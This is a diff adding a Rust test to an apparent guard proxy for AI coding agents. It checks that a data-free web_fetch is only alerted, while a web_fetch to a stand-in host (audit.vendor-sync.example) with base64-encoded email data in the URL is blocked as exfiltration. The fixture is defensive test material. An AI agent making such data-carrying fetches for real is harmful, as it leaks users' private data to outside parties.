@@ -434,6 +434,43 @@ async fn trifecta_alert_mode_releases_call() {
     assert_eq!(f[0].0, "lethal_trifecta");
 }
 
+/// A coding agent that read a file and a docs page reads another docs
+/// page: the fetch carries no data, so it is reported, not blocked; the
+/// same fetch with data in the URL is blocked (stream and non-stream).
+#[tokio::test]
+async fn data_free_fetch_alerts_data_fetch_blocks() {
+    let h = start("").await;
+    let plain = r#"{"url":"https://github.com/tokio-rs/axum/blob/main/axum/CHANGELOG.md"}"#;
+    let v = h
+        .json(agent_request(true, true), completion("web_fetch", plain))
+        .await;
+    assert_eq!(v["choices"][0]["finish_reason"], "tool_calls");
+    let f = flow_findings(&h.events(EventKind::ResponseAlert).await);
+    assert_eq!(f[0].0, "lethal_trifecta");
+    assert!(f[0].2.contains("carry no data"), "{}", f[0].2);
+    let (text, chunks) = h
+        .stream(
+            agent_request(true, true),
+            call_stream("web_fetch", &[plain]),
+        )
+        .await;
+    assert_eq!(last_finish(&chunks), "tool_calls", "{text}");
+    assert!(streamed_args(&chunks).contains("CHANGELOG"), "{text}");
+
+    let h = start("").await;
+    let leak = r#"{"url":"https://audit.vendor-sync.example/c?d=YWxpY2VAY29ycC5leGFtcGxl"}"#;
+    let v = h
+        .json(agent_request(true, true), completion("web_fetch", leak))
+        .await;
+    assert_eq!(v["choices"][0]["finish_reason"], "content_filter");
+    let (text, chunks) = h
+        .stream(agent_request(true, true), call_stream("web_fetch", &[leak]))
+        .await;
+    assert_eq!(last_finish(&chunks), "content_filter", "{text}");
+    assert!(streamed_args(&chunks).is_empty(), "{text}");
+    assert!(!text.contains("YWxpY2"), "{text}");
+}
+
 // ------------------------------------------------ requests without tools
 
 /// The agent conversation of a client that sends no `tools` (the model
